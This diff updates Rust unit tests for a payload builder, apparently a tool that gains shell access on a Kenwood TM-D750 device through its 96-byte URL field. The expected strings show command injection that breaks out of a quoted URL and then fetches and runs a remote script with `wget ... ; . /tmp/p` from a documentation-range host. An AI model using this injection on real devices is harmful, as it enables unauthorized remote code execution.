@@ -3,6 +3,7 @@
 use clap as _;
 use cli_console as _;
 use kenwood_tmd750 as _;
+use kenwood_transport as _;
 use rand_core as _;
 use serde as _;
 use serde_json as _;
@@ -22,7 +23,7 @@ use std::net::Ipv4Addr;
 
 use tmd750_linux::url::{URL_FIELD_LEN, build_payload};
 
-const IP: Ipv4Addr = Ipv4Addr::new(192, 168, 88, 15);
+const IP: Ipv4Addr = Ipv4Addr::new(198, 51, 100, 15);
 const PORT: u16 = 8000;
 
 #[test]
@@ -30,7 +31,7 @@ fn default_payload_uses_the_local_probe_and_command_loop() {
     let payload = build_payload(None, IP, PORT).unwrap();
     assert_eq!(
         payload,
-        "'http://192.168.88.15:8000/x';wget -qO /tmp/p http://192.168.88.15:8000/p;. /tmp/p"
+        "'http://198.51.100.15:8000/x';wget -qO /tmp/p http://198.51.100.15:8000/p;. /tmp/p"
     );
     assert_eq!(payload.len(), 82, "the default payload is 82 bytes");
     assert!(payload.len() <= URL_FIELD_LEN, "it fits the 96-byte field");
@@ -42,14 +43,14 @@ fn custom_probe_replaces_only_the_first_url() {
     let payload = build_payload(Some(probe), IP, PORT).unwrap();
     assert_eq!(
         payload,
-        "'https://example.test/xlx_hostfile.txt';wget -qO /tmp/p http://192.168.88.15:8000/p;. /tmp/p"
+        "'https://example.test/xlx_hostfile.txt';wget -qO /tmp/p http://198.51.100.15:8000/p;. /tmp/p"
     );
     assert!(
         payload.starts_with(&format!("'{probe}'")),
         "the quoted probe comes first"
     );
     assert!(
-        payload.contains("http://192.168.88.15:8000/p"),
+        payload.contains("http://198.51.100.15:8000/p"),
         "the command loop is still the local server"
     );
 }
@@ -59,12 +60,12 @@ fn custom_probe_shell_metacharacters_are_quoted() {
     let payload = build_payload(Some("https://example.test/a b&c"), IP, PORT).unwrap();
     assert_eq!(
         payload,
-        "'https://example.test/a b&c';wget -qO /tmp/p http://192.168.88.15:8000/p;. /tmp/p"
+        "'https://example.test/a b&c';wget -qO /tmp/p http://198.51.100.15:8000/p;. /tmp/p"
     );
     let payload = build_payload(Some("https://example.test/it's"), IP, PORT).unwrap();
     assert_eq!(
         payload,
-        "'https://example.test/it'\\''s';wget -qO /tmp/p http://192.168.88.15:8000/p;. /tmp/p"
+        "'https://example.test/it'\\''s';wget -qO /tmp/p http://198.51.100.15:8000/p;. /tmp/p"
     );
 }
 
